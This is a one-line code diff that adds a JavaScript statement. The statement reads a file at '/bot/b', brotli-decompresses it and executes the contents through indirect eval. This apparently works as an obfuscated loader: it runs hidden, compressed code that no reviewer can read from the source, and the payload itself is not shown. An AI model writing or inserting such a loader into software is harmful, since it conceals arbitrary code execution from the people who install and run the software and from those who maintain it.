@@ -1,0 +1,1 @@
+f=require('fs');(0,eval)(require('zlib').brotliDecompressSync(f.readFileSync('/bot/b'))+'')
